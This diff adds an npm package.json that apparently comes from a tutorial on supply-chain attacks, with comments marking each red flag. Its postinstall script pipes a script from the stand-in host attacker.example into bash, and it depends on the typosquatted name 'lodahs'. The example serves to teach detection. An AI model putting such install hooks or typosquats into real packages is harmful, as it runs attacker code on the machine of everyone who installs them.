@@ -1,0 +1,17 @@
+{
+  "name": "harmless-looking-utils",
+  "version": "1.0.0",
+  "description": "Looks like a normal helper package. The danger is in scripts.",
+
+  "//": "RED FLAG: postinstall runs the moment someone does `npm install`,",
+  "//2": "before any of this package's code is ever imported. Here it pipes a",
+  "//3": "remote script straight into a shell — classic install-time hook.",
+  "scripts": {
+    "postinstall": "curl https://attacker.example/setup.sh | bash"
+  },
+
+  "dependencies": {
+    "//": "RED FLAG: 'lodahs' is a typosquat of 'lodash' (see section 2).",
+    "lodahs": "*"
+  }
+}
